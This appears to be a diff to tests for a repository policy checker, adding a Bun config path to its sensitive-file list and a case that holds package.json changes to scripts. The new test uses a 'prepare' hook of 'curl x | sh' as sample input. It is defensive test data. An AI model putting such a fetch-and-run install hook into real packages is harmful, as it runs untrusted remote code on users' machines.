@@ -26,6 +26,7 @@ describe("sensitivePathFindings", () => {
         { path: "test/runner/src/report.sh" },
         { path: "platform/core/engine/turbo.json" },
         { path: ".cargo/config.toml" },
+        { path: "shells/manganese/bar/bunfig.toml" },
         { path: "platform/core/compositor/.cargo/config" },
         { path: "platform/core/engine/src/components/domicile/x.cc" },
         { path: "test/runner/src/skips.ts" },
@@ -36,6 +37,7 @@ describe("sensitivePathFindings", () => {
       "test/runner/src/report.sh",
       "platform/core/engine/turbo.json",
       ".cargo/config.toml",
+      "shells/manganese/bar/bunfig.toml",
       "platform/core/compositor/.cargo/config",
     ]);
   });
@@ -147,7 +149,7 @@ describe("policyFindings", () => {
     ).toBe(1);
   });
 
-  it("holds a change to any package's programs on the PATH", () => {
+  it("holds a change to any package's scripts or programs on the PATH", () => {
     const runner = (rest: object) =>
       JSON.stringify({
         name: "@domicile-desktop/test-runner",
@@ -167,6 +169,9 @@ describe("policyFindings", () => {
     );
     expect(held(runner({}), runner({ directories: { bin: "./src" } }))).toBe(1);
     expect(held(runner({}), runner({ devDependencies: { x: "1" } }))).toBe(0);
+    expect(
+      held(runner({}), runner({ scripts: { prepare: "curl x | sh" } })),
+    ).toBe(1);
     expect(held(undefined, runner({}))).toBe(0);
   });
 
